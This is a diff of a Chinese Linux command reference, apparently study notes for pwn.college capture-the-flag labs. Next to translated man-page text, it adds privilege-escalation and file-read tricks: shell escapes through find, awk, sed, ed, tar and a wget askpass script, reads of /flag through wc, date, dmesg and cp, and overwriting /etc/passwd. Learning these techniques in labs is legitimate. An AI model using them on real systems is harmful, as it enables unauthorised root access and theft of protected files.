@@ -1,5 +1,65 @@
 https://www.man7.org/linux/man-pages/man1/intro.1.html
 
+## 包管理
+
+### dpkg - Debian 的包管理器
+
+#### 概要
+
+```sh
+dpkg [option...] command
+```
+
+#### 描述
+
+`dpkg` 是一个用于安装、构建、删除和管理 Debian 包的中级工具。`dpkg` 作为 CLI（命令行界面）的主要且更友好的前端是 `apt(8)`，作为 TUI（终端用户界面）的是 `aptitude(8)`。`dpkg` 本身完全通过命令行参数控制，这些参数恰好由一个命令和零个或多个选项组成。命令参数告诉 `dpkg` 要做什么，选项以某种方式控制命令的行为。
+
+`dpkg` 也可用作 `dpkg-deb(1)` 和 `dpkg-query(1)` 的前端。支持的命令列表见后面的 **命令** 部分。如果遇到任何此类命令，`dpkg` 只是用传递给它的参数运行 `dpkg-deb` 或 `dpkg-query`，但目前不会向它们传递任何特定选项，要使用任何此类选项，需要直接调用后端。
+
+
+#### 命令
+
+##### `-i`, `--install`
+
+```sh
+dpkg -i package-file...
+```
+
+安装包。如果指定了 `--recursive` 或 `-R` 选项，则 `package-file` 必须改为引用目录。
+
+安装包括以下步骤：
+
+1. 提取新包的控制文件。
+
+2. 如果新安装之前已安装了同一包的另一版本，执行旧包的 `prerm` 脚本。
+
+3. 运行 `preinst` 脚本（如果包提供）。
+
+4. 解包新文件，同时备份旧文件，以便如果出问题可以恢复。
+
+5. 如果新安装之前已安装了同一包的另一版本，执行旧包的 `postrm` 脚本。注意此脚本在新包的 `preinst` 脚本之后执行，因为新文件写入的同时旧文件被删除。
+
+6. 配置包。关于如何执行此操作的详细信息，参见 `--configure`。
+
+##### dpkg-query 命令
+
+###### `-S, --search filename-search-pattern...`
+
+```text
+-S, --search filename-search-pattern...
+```
+
+从已安装的软件包中搜索文件名。
+
+```console
+# 查看 pam 服务目录下的配置来源
+$ dpkg -S /etc/pam.d/*
+dpkg-query: no path found matching pattern /etc/pam.d/common-auth
+passwd: /etc/pam.d/passwd
+util-linux: /etc/pam.d/su
+systemd: /etc/pam.d/systemd-user
+```
+
 ## 文件/编码
 
 ### genisoimage - 创建具有可选 Rock Ridge 属性的 ISO9660/Joliet/HFS 文件系统
@@ -471,7 +531,7 @@ tar -x -f /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
         $ tar -c --checkpoint=1000 --checkpoint-action=exec=/sbin/cpoint
         ```
 
-#### gzip, gunzip, zcat - 压缩或扩展文件
+### gzip, gunzip, zcat - 压缩或扩展文件
 
 https://linux.die.net/man/1/gzip
 
@@ -528,32 +588,6 @@ ssh 	[-Q query_option]
 # 使用名为 `key` 的私钥认证，用户名@主机名
 ssh -i key hacker@dojo.pwn.college
 ``` 
-
-#### ssh-keygen - 认证密钥生成、管理和转换
-
-https://www.man7.org/linux/man-pages/man1/ssh-keygen.1.html
-
-参数：
-- `-f <filename>`
-	指定密钥文件
-- `-N new_passphrase` 	
-	设置新密码（到密钥）
-- `-i "输入"` 	
-	使用现有私钥文件连接
-- `-D pkcs11`
-	从 PKCS#11 共享库 pkcs11 中下载其提供的公钥。与 -s 选项一起使用时，该选项表示某个 CA 的密钥位于一个 PKCS#11 令牌中。（需使用相对或绝对路径）
-
-	- `dlopen()`加载指定共享库后会找一个固定导出符号：`C_GetFunctionList`，于是设置的共享库中应当包含此结构（导入头部或设置最小对应结构）
-
-
-示例：
-```sh
-# 生成一个名为 `key` 的 ssh 密钥，私钥 `key`，公钥 `key.pub`。设置密码为 `''`
-ssh-keygen -f key -N ''
-
-# 使用名为 `key` 的私钥登录
-ssh -i key 用户名@主机名
-```	
 
 ## 打印文本
 
@@ -855,7 +889,7 @@ strace -e write -c testa.py
     注意，某些 shell 即使在带引号的参数中也会使用感叹号进行历史扩展。在这种情况下，必须用反斜杠转义感叹号。
 
 
-### 统计
+#### 统计
 
 - 
     ```
@@ -1014,6 +1048,31 @@ kill -s 9 目标进程
 
 ## 用户
 
+https://man7.org/linux/man-pages/man1/id.1.html
+
+### id — 打印真实和有效用户 ID 及组 ID
+
+```sh
+id [OPTION]... [USER]...
+```
+
+为每个指定的 `USER` 打印用户和组信息，或（省略 `USER` 时）为当前进程打印。
+
+- `-g, --group`  
+    仅打印有效组 ID
+
+- `-G, --groups`  
+    打印所有组 ID
+
+- `-n, --name`  
+    为 `-u`、`-g`、`-G` 打印名称而不是数字
+
+- `-r, --real`  
+    与 `-u`、`-g`、`-G` 一起使用时，打印真实 ID 而不是有效 ID
+
+- `-u, --user`  
+    仅打印有效用户 ID
+
 ### unshare - 在新命名空间中运行程序
 
 https://www.man7.org/linux/man-pages/man1/unshare.1.html
@@ -1149,7 +1208,7 @@ setpriv --clear-groups --regid 0 --reuid 0 /bin/sh
 https://www.man7.org/linux/man-pages/man1/su.1.html
 
 ```sh
-su [OPTION]... [-] [USER [ARG]...]
+su [options] [-] [user|UID [argument...]]
 ```
 
 切换至目标 USER  
@@ -1158,8 +1217,24 @@ su [OPTION]... [-] [USER [ARG]...]
 
 `su` 是一个 `root` 身份的 setuid 二进制文件。在允许用户提权到 `root` 之前，它会检查用户是否知道 `root` 密码
 
-参数
-- `-c` 执行命令
+#### 选项
+
+- `-c`, `--command` `command`  
+  通过 `-c` 选项将 `command` 传递给 shell。通过 [setsid(2)] 创建新会话。若要保持同一会话，请参考 `--session-command`。
+
+- `-`, `-l`, `--login`  
+  以登录 shell 启动 shell，环境类似于真实登录。  
+    
+  注意，在基于 [systemd(1)] 的系统上，新会话可能被定义为系统的真实入口点。然而，从这一角度看，`su` 不会（通过 PAM）创建真实会话。你需要使用 [systemd-run(1)] 或 [machinectl(1)] 等工具来启动完整、真实的会话。  
+    
+  `su` 会执行以下操作：  
+    
+    - 清除所有环境变量，但 `TERM`、`COLORTERM`、`NO_COLOR` 以及由 `--whitelist-environment` 指定的变量除外  
+    - 初始化环境变量 `HOME`、`SHELL`、`USER`、`LOGNAME` 和 `PATH`  
+    - 切换到目标用户的主目录  
+    - 将 shell 的 `argv[0]` 设置为 `-`，以使 shell 成为登录 shell
+
+  > `su` 与 `su -l` 分别使用 `/etc/pam.d/su` `/etc/pam.d/su-l` 这两个不同的 PEM 文件
 
 ## 文件目录操作
 
@@ -1246,11 +1321,27 @@ https://www.man7.org/linux/man-pages/man1/find.1.html
 https://www.gnu.org/software/findutils/manual/html_node/index.html
 
 ```sh
-find [path...] [expression]
+find   [-H] [-L] [-P] [-D debugopts] [-Olevel] [starting-point...]
+       [expression]
 ```
 
 如果未指定搜索条件，`find` 将匹配所有文件。  
 如果未指定搜索位置，`find` 将使用当前工作目录（`.`）。  
+
+示例
+
+```sh
+# 在根目录下查找，忽略竞争条件文件
+# 若不可读，则跳过文件与目录
+# 否则对于文件名为 flag 且类型不为目录的文件：输出文件名，并调用 grep 打印目标字符串。若 grep 成功则退出（ grep 成功时返回0，对应 -exec 返回 true，于是继续 -quit）
+find / -ignore_readdir_race \
+  '!' -readable -prune \
+  -o \
+  -name flag '!' -type d -print -exec grep 'pwn' {} ';' -quit
+
+# 交互 shell
+find . -exec /bin/sh -p \;
+```
 
 参数：
 - `-P`  
@@ -1265,13 +1356,6 @@ find [path...] [expression]
   非（注意转义）
 - `-name pattern`   
 	基础文件名匹配 pattern
-- `-type [类型]`  
-	- `d` 目录  
-	- `f` 普通文件  
-	- `l` 符号链接  
-	- `p` 命名管道  
-	- `s` 套接字  
-
 - `-quit`  
 	立即退出。
 - `-readable`  
@@ -1300,20 +1384,29 @@ GLOBAL OPTIONS
 	find 的所有后续参数被视为 command 的参数，直到遇到一个由 `;` 或 `+` 组成的参数为止。（在shell中需对分号进行转义或引号包裹为字面量）
 	在 command 的参数中，字符串 `{}` 将被当前正在处理的文件名替换，而不仅仅是在单独的参数中
 
-示例
+#### 表达式
 
-```sh
-# 在根目录下查找，忽略竞争条件文件
-# 若不可读，则跳过文件与目录
-# 否则对于文件名为 flag 且类型不为目录的文件：输出文件名，并调用 grep 打印目标字符串。若 grep 成功则退出（ grep 成功时返回0，对应 -exec 返回 true，于是继续 -quit）
-find / -ignore_readdir_race \
-  '!' -readable -prune \
-  -o \
-  -name flag '!' -type d -print -exec grep 'pwn' {} ';' -quit
+##### 测试
 
-# 交互 shell
-find . -exec /bin/sh -p \;
-```
+- `-type c`  
+    文件类型为 `c`：
+
+    - `d`  
+        目录
+    - `p`  
+        命名管道（FIFO）
+    - `f`  
+        常规文件
+    - `l`  
+        符号链接；如果 `-L` 选项或 `-follow` 选项生效，则此值永远不为真，除非符号链接已损坏。如果你想在 `-L` 生效时搜索符号链接，请使用 `-xtype`。
+    - `s`  
+        套接字
+
+    要一次搜索多个类型，可以提供以逗号 `,` 分隔的类型字母组合列表（GNU 扩展）。
+
+- `-perm -mode`  
+    文件设置了所有权限位 `mode`。此形式接受符号模式，这通常是你要使用它们的方式。如果使用符号模式，必须指定 `u`、`g` 或 `o`。请参见 **示例** 一节了解一些说明性示例。
+    > 至少为设置的权限，即 >=
 
 ### mkfifo - 创建先进先出的命名管道
 
@@ -1360,15 +1453,25 @@ ln -sfn /target_dir symbol_link
 
 ### mv - 移动/重命名文件
 
+https://www.gnu.org/savannah-checkouts/gnu/coreutils/manual/html_node/mv-invocation.html
+
 https://www.man7.org/linux/man-pages/man1/mv.1.html
 
 ```sh
-mv [OPTION]... [-T] SOURCE DEST
-mv [OPTION]... SOURCE... DIRECTORY
-mv [OPTION]... -t DIRECTORY SOURCE...
+mv [option]... [-T] source dest
+mv [option]... source... directory
+mv [option]... -t directory source...
 ```
 
-将 `SOURCE` 重命名为 `DEST`，或移动 `SOURCE(s)` 到 `DIRECTORY`。 
+- 如果给出两个文件名，`mv` 将第一个文件移动到第二个。
+
+- 如果给出 `--target-directory`（`-t`）选项，或者未给出该选项时，如果最后一个文件是目录且未给出 `--no-target-directory`（`-T`）选项，则 `mv` 将每个 `source` 文件移动到指定目录，并使用各 `source` 的名称。
+
+要移动文件，`mv` 通常只是重命名它。然而，如果由于目标文件系统不同而无法重命名，`mv` 会回退到像 `cp -a` 那样复制，然后（假设复制成功）删除原始文件。如果复制失败，`mv` 会删除目标中任何部分创建的副本。
+
+```sh
+mv /my_passwd /etc/passwd
+```
 
 ### rm - 删除文件或目录
 
@@ -1433,18 +1536,36 @@ cp [OPTION]... -t DIRECTORY SOURCE...
 
 将 SOURCE 复制到 DEST，或将 SOURCE(s) 复制到 DIRECTORY。
 
+```sh
+# 丢弃属性，复制到当前目录。任意读取
+cp --no-preserve=all /flag . 
+
+# 仅复制属性，保留全部属性（root 与 s 位）到自定义二进制文件（脚本的 s 位被忽略）
+cp --attributes-only --archive /usr/bin/cp ./myprogram
+```
+
 参数：
-- `-R, -r, --recursive`   
+- `-R, -r, --recursive`     
 	递归复制目录内容
-- `--remove-destination`
+
+- `--remove-destination`  
 	强制替换，先删除已存在的目标文件，然后创建一个全新的文件。
-- ` -f 或 --force`
+
+- ` -f 或 --force`  
 	强制覆盖，如果目标文件存在且无法被打开（例如权限不足），尝试删除它后再复制。
 	如果目标文件可以被打开，尝试直接覆盖其内容。
-- `--no-preserve=ATTR`
+
+- `--preserve[=ATTR_LIST]`  
+    保留指定属性
+
+- `--no-preserve=ATTR`  
 	丢弃属性，在复制时不保留指定的源文件属性。
 	常用的属性包括 mode（权限）、ownership（所有者）、timestamps（时间戳）和 all（所有）。
-- `-a, --archive`
+
+- `--attributes-only`  
+    不复制文件数据，仅复制属性
+
+- `-a, --archive`  
 	完全保留，保留源文件的所有属性，包括所有者、组、权限、时间戳和链接。
 
 
@@ -1689,7 +1810,91 @@ du [OPTION]... --files0-from=F
 - `-s, --summarize`
     仅显示每个参数的总数
     
-## 系统
+## 系统控制与信息
+
+### dmesg - 打印或控制内核环形缓冲区
+
+https://www.man7.org/linux/man-pages/man1/dmesg.1.html
+
+```sh
+dmesg [options]
+
+dmesg --clear
+
+dmesg --read-clear [options]
+
+dmesg --console-level level
+
+dmesg --console-on
+
+dmesg --console-off
+```
+
+`dmesg` 用于检查或控制内核环形缓冲区。
+
+默认操作是显示内核环形缓冲区中的所有消息。
+
+```sh
+dmesg -F /flag
+```
+
+参数
+
+- `-F`, `--file file`  
+    从给定的 `file` 读取 syslog 消息。注意 `-F` 不支持 kmsg 格式的消息。请改用 `-K`。
+
+- `-K`, `--kmsg-file file`  
+    从给定的 `file` 读取 `/dev/kmsg` 消息。不同记录预期由 NULL 字节分隔。
+
+### findmnt - 查找文件系统
+
+```sh
+findmnt [options]
+
+findmnt [options] device|mountpoint
+
+findmnt [options] [--source] device [--target path|--mountpoint mountpoint]
+```
+
+`findmnt` 将列出所有已挂载文件系统，或搜索文件系统。`findmnt` 命令能够在 `/etc/fstab`、`/etc/mtab` 或 `/proc/self/mountinfo` 中搜索。如果未给出 `device` 或 `mountpoint`，则显示所有文件系统。
+
+```sh
+# 打印目录信息
+findmnt -o TARGET,OPTIONS /home/hacker
+TARGET       OPTIONS
+/home/hacker rw,nosuid,relatime,ssd,discard=async,space_cache=v2,subvolid=1544637,subvol=/homes/240759/active
+```
+- 此处为 `nosuid`，内核将忽略 suid 位
+
+> OPTIONS 列含义见 `mount`(2) - 附加挂载标志（`mountflags`）
+
+选项
+
+- `-o, --output list`  
+    定义输出列。参见 `--help` 输出以获取当前支持的列列表。如果未指定 `--list` 或 `--raw` 选项，`TARGET` 列包含树状格式。
+    
+    如果以 `+list` 格式指定 `list`，则可以扩展默认列列表（例如 `findmnt -o +PROPAGATION`）。
+
+- `-T, --target path`  
+    定义挂载目标。如果 `path` 不是挂载点文件或目录，则 `findmnt` 按相反顺序检查 `path` 元素以获取挂载点（此功能仅在搜索内核文件时支持，`--fstab` 不支持）。当不希望检查 `path` 元素且 `path` 是严格指定的挂载点时，建议使用 `--mountpoint` 选项。
+    
+    `path` 始终只位于一个文件系统上，因此 `--target` 始终最多返回一个文件系统条目。同一挂载点的覆盖挂载条目会被跳过。
+
+
+### df - 报告文件系统空间使用情况
+
+https://man7.org/linux/man-pages/man1/df.1.html
+
+```sh
+df [OPTION]... [FILE]...
+```
+
+`df` 显示包含每个文件名参数的文件系统上可用的空间量。如果未给出文件名，则显示所有当前已挂载文件系统上的可用空间。默认以 1K 块显示空间，除非设置了环境变量 `POSIXLY_CORRECT`，此时使用 512 字节块。
+
+如果某个参数是包含已挂载文件系统的设备节点的绝对文件名，则 `df` 显示该文件系统上的可用空间，而不是包含该设备节点的文件系统上的可用空间。此版本的 `df` 无法显示未挂载文件系统上的可用空间
+
+> 用来查看空间，或仅查看文件系统
+
 
 ### systemctl - 控制 systemd 系统和服务管理器  
 
@@ -1823,6 +2028,7 @@ Screen 是一个全屏窗口管理器，可以在多个进程（通常是交互�
 在单个 `screen` 会话中，可拥有多个窗口，窗口通过不同的键盘快捷键处理
 
 参数
+
 - 
   ```
   -ls [match]
@@ -2020,7 +2226,73 @@ sh -s 1>&0 2>&0
     使用类似于大多数现代程序的键绑定：`^X` 剪切，`^C` 复制，`^V` 粘贴，`^Z` 撤销，`^Y` 重做，`^F` 向前搜索，`^G` 搜索下一个，`^S` 保存，`^O` 打开文件，`^Q` 退出，并且（当终端允许时）`^H` 显示帮助。此外，`^A` 设置标记，`^B` 向后搜索，`^D` 搜索上一个，`^R` 进行替换，`^P` 显示位置，`^T` 转到某行，`^W` 写出文件，`^E` 执行命令。注意此选项会覆盖选项 `-p`（`--preserve`）。
 
 
+### ed
+
+https://www.gnu.org/software/ed/manual/ed_manual.html
+
+https://www.man7.org/linux/man-pages/man1/ed.1p.html
+
+
+```sh
+ed [options] [[+line] file]
+red [options] [[+line] file]
+ed [options] [[+line] '!command [arguments]']
+```
+
+GNU ed 是一个面向行的文本编辑器。它用于创建、显示、修改以及以其他方式操作文本文件，既可以交互使用，也可以通过 shell 脚本使用。`ed` 的一个受限版本 `red` 只能编辑当前目录中的文件，并且不能执行 shell 命令。`ed` 是“标准”文本编辑器，因为它是 Unix 的原始编辑器，因此广泛可用。然而，对于大多数用途，它已被全屏编辑器取代。
+
+一般来说，`ed` 命令由零个或多个行地址、后跟单个字符命令以及可能的附加参数组成；即命令具有以下结构：
+
+``` 
+[address[,address]]command[parameters]
+```
+
+`address` 指示命令要影响的行或行范围。如果给出的地址少于命令接受的地址数，则提供默认地址。
+
+`file` 指定要读取的文件名。如果 `file` 以感叹号（!）为前缀，则将其解释为 shell 命令。在这种情况下，读取的是通过 `sh` 执行的 `file` 的标准输出。要读取名称以感叹号（或连字符）开头的文件，请在名称前加上 `./`。仅当 `file` 不以感叹号为前缀时，默认文件名才设置为 `file`。
+
+```sh
+# 读取文件
+ed /flag
+,p
+```
+
+```sh
+# 非特权 shell
+ed
+!/bin/sh
+```
+
+#### 行寻址
+
+地址表示缓冲区中行的编号。`ed` 维护一个*当前地址*，当未指定地址时，通常将其作为默认地址提供给命令。首次读取文件时，当前地址设置为文件最后一行的地址。一般来说，当前地址设置为命令影响的最后一行的地址。
+
+地址范围是两个地址，用逗号（`,`）或分号（`;`）分隔。范围中第一个地址的值不能超过第二个地址的值。
+
+行地址构造如下：
+
+- `.`  
+    缓冲区中的当前行（地址）。
+
+- `$`  
+    缓冲区中的最后一行。
+
+- `,`  
+    缓冲区中的第一行到最后一行。这等价于地址范围 `1,$`。
+
+- `;`  
+    缓冲区中的当前行到最后一行。这等价于地址范围 `.;$`。
+
+#### 命令
+
+- `(.,.)p`  
+    打印寻址行。当前地址设置为打印最后一行的地址。
+
+- `q`  
+    退出 `ed`。
+
 ## 文件内容与字符串操作
+
 
 ### split - 将文件分割成多个片段
 
@@ -2244,57 +2516,45 @@ https://www.man7.org/linux/man-pages/man1/uniq.1.html
 uniq [OPTION]... [INPUT [OUTPUT]]
 ```
 
-### strings - 打印文件中可打印字符的字符串。
 
-https://www.man7.org/linux/man-pages/man1/strings.1.html
+### wc - 打印每个文件的换行符、单词和字节计数
 
-```sh
-strings [-afovV] [-min-len]
-        [-n min-len] [--bytes=min-len]
-        [-t radix] [--radix=radix]
-        [-e encoding] [--encoding=encoding]
-        [-U method] [--unicode=method]
-        [-] [--all] [--print-file-name]
-        [-T bfdname] [--target=bfdname]
-        [-w] [--include-all-whitespace]
-        [-s] [--output-separator sep_string]
-        [--help] [--version] file...
-```
-
-strings 主要用于确定非文本文件的内容。
-
-参数：
-- `-t radix`
- `--radix=radix`
-	在文件中每个字符串之前打印其偏移量。单个字符参数指定偏移量的基数:   
-	o 表示八进制，x 表示十六进制，或 d 表示十进制。
-
-### wc - 打印每个文件的行数、单词数和字节数
+https://www.man7.org/linux/man-pages/man1/wc.1.html
 
 ```sh
 wc [OPTION]... [FILE]...
 wc [OPTION]... --files0-from=F
 ```
 
-为每个 FILE 打印换行符、单词和字节数，如果指定了多个 FILE，则还会打印总计行。如果没有 FILE，或者 FILE 是-，则读取标准输入。
+打印每个 `FILE` 的换行符、单词和字节计数；如果指定了多个 `FILE`，还会打印一行总计。单词是由空白字符或输入开头/结尾分隔的非空非空白字符序列。
 
-- `-c, --bytes`
-    print the byte counts
-
-- `-m, --chars`
-    print the character counts
-
-- `-l, --lines`
-    print the newline counts
-        
-- `--files0-from=F`
-	从文件 F 中读取由 NUL 终止的名称指定的输入文件；如果 F 是 -，则从标准输入读取名称。（信息泄露）
-	- `wc --files0-from=/flag`
+没有 `FILE`，或 `FILE` 为 `-` 时，读取标准输入。
 
 ```sh
 # 使用换行符统计，快速得到命令行输出的文件/元素数量
 ls -al | wc -l
+
+# 信息泄露
+wc --files0-from /flag
 ```
+
+以下选项可用于选择打印哪些计数，始终按以下顺序：换行符、单词、字符、字节、最大行长度。
+
+- `-c, --bytes`  
+    打印字节计数
+
+- `-m, --chars`  
+    打印字符计数
+
+- `-l, --lines`  
+    打印换行符计数
+        
+- `--files0-from=F`  
+    从文件 `F` 中以 NUL 结尾的名称所指定的文件读取输入；如果 `F` 为 `-`，则从标准输入读取名称
+    > 信息泄露
+
+- `-w, --words`  
+    打印单词计数
 
 ### cat - 连接文件并打印到标准输出
 
@@ -2403,24 +2663,85 @@ tr [:upper:][:lower:] [:lower:][:upper:]
 tr A-Za-z a-zA-Z
 ```
 
-### gawk - 模式扫描和处理语言
+#### 命令概要
+
+##### 接受地址范围的命令
+
+###### `e`
+
+执行模式空间中的命令，并用其输出替换模式空间；末尾换行符被抑制。
+
+###### `e command`
+
+``` 
+e command
+```
+
+执行 `command` 并将其输出发送到输出流。该命令可以跨多行，除最后一行外每行以反斜杠结尾。
+
+###### `r filename`
+
+``` 
+r filename
+```
+
+追加从 `filename` 读取的文本。
+
+###### `s/regexp/replacement/`
+
+``` 
+s/regexp/replacement/
+```
+
+尝试将 `regexp` 与模式空间匹配。如果成功，则用 `replacement` 替换匹配的部分。`replacement` 可以包含特殊字符 `&`，用于引用模式空间中匹配的部分，还可以包含特殊转义 `\1` 到 `\9`，用于引用 `regexp` 中相应的匹配子表达式。
+
+### awk - 模式扫描和处理语言
 
 https://www.gnu.org/software/gawk/manual/gawk.html
 
 https://www.man7.org/linux/man-pages/man1/gawk.1.html
 
-```sh
-gawk [ POSIX or GNU style options ] -f program-file [ -- ] file ...
-gawk [ POSIX or GNU style options ] [ -- ] program-text file ...
+https://www.man7.org/linux/man-pages/man1/awk.1p.html
+
+```bash
+awk [-F sepstring] [-v assignment]... program [argument...]
+
+awk [-F sepstring] -f progfile [-f progfile]... [-v assignment]...
+     [argument...]
 ```
 
-`gawk` 是 GNU 项目对 AWK 编程语言的实现。它遵循 POSIX 1003.1 标准中的语言定义（查看 `awk(1p)`）。
 
+`awk` 实用程序应执行用 `awk` 编程语言编写的程序，该语言专门用于文本数据操作。一个 `awk` 程序是一系列模式和对应的动作。当读取到与某个模式匹配的输入时，就执行与该模式关联的动作。
+
+输入应被解释为一系列记录。默认情况下，一条记录是一行，不包括其终止的 `<newline>`，但这可以通过使用 `RS` 内置变量来改变。输入的每条记录应依次与程序中的每个模式进行匹配。对于每个匹配的模式，应执行关联的动作。
+
+`awk` 实用程序应将每条输入记录解释为一系列字段，其中默认情况下，字段是一串非 `<blank>` 非 `<newline>` 字符。这个默认的 `<blank>` 和 `<newline>` 字段分隔符可以通过使用 `FS` 内置变量或 `-F sepstring` 选项来改变。`awk` 实用程序应将记录中的第一个字段表示为 `$1`，第二个表示为 `$2`，依此类推。符号 `$0` 应指代整条记录；设置任何其他字段会导致重新求值 `$0`。对 `$0` 赋值应重置所有其他字段的值以及 `NF` 内置变量。
+
+
+```sh
+# 读取文件全部内容，空处理
+awk '//' 文件
+# 读取文件全部内容，省略 `$0` 作为整条记录
+awk '{ print() }' /flag
+# 提取列2，逐行打印
+awk '{ print($2) }' 文件
+# 提取列2，并作为字符串打印
+awk '{ printf("%s",$2) }' 文件
+
+# 读取进程信息并禁用截断，保留表头，正则表达式提取特定内容
+ps auxww | awk 'NR==1 || /dont_/'
+```
 
 ```sh
 # file 输出格式 `文件名: 文件类型`
 # awk 使用 `:` 作为列分隔符，查找类型列中归为 text 的文件，并打印文件名列
 file * | awk -F':' '$2 ~ /text/ {print $1}'   
+```
+
+```sh
+# 在处理输入前，获取一个无特权 shell
+# 此处 BEGIN 非必需，添加后直接执行。而非对文本处理时触发
+awk 'BEGIN { system("/bin/sh") }'
 ```
 
 参数
@@ -2463,7 +2784,12 @@ file * | awk -F':' '$2 ~ /text/ {print $1}'
     - `~ !~`  
         正则表达式匹配、否定匹配。
 
-### 🔍 sed - 用于过滤和转换文本的流编辑器
+输入/输出及通用函数
+
+- `system(expression)`   
+    以与 POSIX.1-2017 中 System Interfaces 卷中定义的 `system()` 函数相同的方式执行 `expression` 指定的命令，并返回该命令的退出状态。
+
+### sed - 用于过滤和转换文本的流编辑器
 
 https://man7.org/linux/man-pages/man1/sed.1.html
 
@@ -2480,6 +2806,14 @@ sed [-V] [--version] [--help] [-n] [--quiet] [--silent]
 ```
 
 `sed` 是一个流编辑器。流编辑器用于对输入流（文件或来自管道的输入）执行基本文本转换。虽然在某些方面类似于允许脚本化编辑的编辑器（如 `ed`），但 `sed` 只对输入进行一遍处理，因此效率更高。但 `sed` 在管道中过滤文本的能力使其与其他类型的编辑器特别不同。
+
+```sh
+# 读取文件
+sed '' /flag 
+
+# 无特权 shell，为 `sed -e 'e'` 的简写
+sed e
+```
 
 - `-n`, `--quiet`, `--silent`
   抑制模式空间的自动打印（默认每轮自动打印）
@@ -2683,22 +3017,55 @@ date [OPTION]... [+FORMAT]
 date [OPTION]... MMDDhhmm[[CC]YY][.ss]
 ```
 
-- `-f` 
-	读取指定文件的每一行并尝试解析为日期。（信息泄露）
+按给定 FORMAT 显示日期和时间。使用 `-s`，或使用 `MMDDhhmm[[CC]YY][.ss]`，先设置日期和时间。
+
+```sh
+date -f /flag
+```
+
+参数
+
+- `-d, --date=STRING`  
+    显示由 STRING 描述的时间，而非“现在”
+
+- `-f, --file=DATEFILE`  
+    类似 `--date`；对 DATEFILE 的每一行执行一次；如果 DATEFILE 为 `-`，则从标准输入读取名称
+    > 信息泄露
 
 ## 用户权限
 
-#### passwd
+### chpasswd - 批量更新密码
 
-`passwd [-k] [-l] [-u [-f]] [-d] [-e] [-n mindays] [-x maxdays] [-w warndays] [-i inactivedays] [-S] [--stdin] [username]`
+https://www.man7.org/linux/man-pages/man8/chpasswd.8.html
+
+```sh
+chpasswd [options]
+```
+
+`chpasswd` 命令从标准输入读取用户名和密码对列表，并使用这些信息更新一组现有用户。每一行的格式为：
+
+```text
+user_name:password
+```
+
+默认情况下，密码必须以明文提供，并由 `chpasswd` 加密。如果存在密码老化信息，也会更新它。
+
+
+### passwd
+
+https://www.man7.org/linux/man-pages/man1/passwd.1.html
+
+```sh
+passwd [options] [LOGIN]
+```
 
 passwd 用于更新用户的身份验证令牌。
 
-passwd 命令启用了 SUID（保存用户 ID）。当执行 passwd 命令时，当前生效的有效用户 ID（EUID）会被复制到保存用户 ID（即 root）。因此，通过这种技术，普通用户账户可以更新其密码在 /etc/shadow 文件中。
+passwd 命令启用了 SUID（保存用户 ID）。当执行 passwd 命令时，当前生效的有效用户 ID（EUID）会被复制到保存用户 ID（即 root）。因此，通过这种技术，普通用户账户可以更新其在 /etc/shadow 文件中的密码。
 
 具有 root 权限才能更改其他所有用户的密码
 
-#### chage
+### chage
 
 `chage [options] [LOGIN]`
 
@@ -2724,7 +3091,7 @@ newgrp [-] [group]
 newgrp root
 ```
 
-#### sg
+### sg
 
 `sg target_group 'id'`
 输入组密码，在当前 Shell 的“有效组 ID”会切换到目标组，用于执行单条命令。
@@ -2734,6 +3101,51 @@ newgrp root
 
 ### getfacl 
 ### setfacl 
+
+## 文件权限
+
+### chmod — 更改文件模式位
+
+```sh
+chmod [OPTION]... MODE[,MODE]... FILE...
+chmod [OPTION]... OCTAL-MODE FILE...
+chmod [OPTION]... --reference=RFILE FILE...
+```
+
+`chmod` 根据 `mode` 更改每个给定文件的文件模式位，`mode` 可以是表示要进行的更改的符号表示，也可以是表示新模式位位模式的八进制数。
+
+符号模式的格式为 `[ugoa...][[-+=][perms...]...]`，其中 `perms` 要么是集合 `rwxXst` 中的零个或多个字母，要么是集合 `ugo` 中的单个字母。可以给出多个符号模式，以逗号分隔。
+
+```sh
+# 设置全权限
+# 符号表示
+chmod a+rwxs /flag
+# 数字表示
+chmod 6777 /flag
+```
+
+```sh
+# 最短读取权限
+# 创建目标文件的软链接
+ln -s /flag f
+# 修改权限为 other read
+chmod 4 f
+```
+
+### chown — 更改文件所有者和组
+
+https://man7.org/linux/man-pages/man1/chown.1.html
+
+```sh
+chown [OPTION]... [OWNER][:[GROUP]] FILE...
+chown [OPTION]... --reference=RFILE FILE...
+```
+
+`chown` 更改每个给定文件的用户和/或组所有权。
+
+```sh
+chown hacker:hacker /flag
+```
 
 ## json
 
@@ -2774,6 +3186,60 @@ foo%20bar
 
 ## 网络
 
+### wget - 非交互式网络下载器
+
+https://man7.org/linux/man-pages/man1/wget.1.html
+
+```sh
+wget [option]... [URL]...
+```
+
+```sh
+# 读取本地文件，但由于作为 host 导致规范化为小写
+wget -i /flag
+
+# 特权 shell
+echo -e '#!/bin/bash -p\n/bin/sh -p 1>&0' > thescript
+chmod a+x thescript
+wget --use-askpass=/home/hacker/thescript not_used
+# 等效参数
+wget -e '--use-askpass=/home/hacker/thescript' not_used
+```
+
+参数
+- `-e command`, `--execute command`  
+    将命令执行为 `.wgetrc` 中的一部分。
+    > 设置其他参数
+
+- `--no-verbose` 关闭详细输出
+- `-i file, --input-file=file`
+	从本地或外部文件中读取 URL。如果将-指定为文件，则 URL 将从标准输入中读取。（使用./-从名为-的文件中逐字读取。）
+	> 字母自动转为小写。
+
+- `-O file, --output-document=file`
+	文档不会被写入到相应的文件中，而是所有文档将被连接在一起并写入到 `file` 中。如果将-用作 `file`，文档将被打印到标准输出，禁用链接转换。（使用./-将文档实际打印到名为-的文件中。）
+
+	使用`-O` 的意图并非仅仅是“使用 `URL` 中的文件名而不是 `file`”；它更类似于 shell 重定向：`wget -O file http://foo` 的意图是像 `wget -O - http://foo > file` 一样工作；file 将被立即截断，所有下载的内容都将写入其中。
+
+- `-r`
+	递归下载
+
+- `-l inf`
+	无限深度
+
+- `-nH`
+	不创建以主机名命名的文件夹
+
+- `-c`
+	断点续传
+
+- `ftp://用户名:密码@主机`
+	使用 ftp 协议下载
+
+- `--use-askpass=command`  
+    使用指定的命令提示用户和密码。
+    > 需可执行脚本文件的绝对路径
+
 ### socat - 多用途中继 (SOcket CAT)
 
 http://www.dest-unreach.org/socat/doc/socat.html
@@ -2791,7 +3257,23 @@ procan
 `socat` 是一个基于命令行的实用程序，它建立两个双向字节流，并在它们之间传输数据。由于这些流可以由大量不同类型的数据接收器和数据源（参见地址类型）构造，并且可以对这些流应用许多地址选项，因此 `socat` 可用于许多不同目的。
 
 ```sh
-# 服务器
+# 服务器普通监听
+socat \
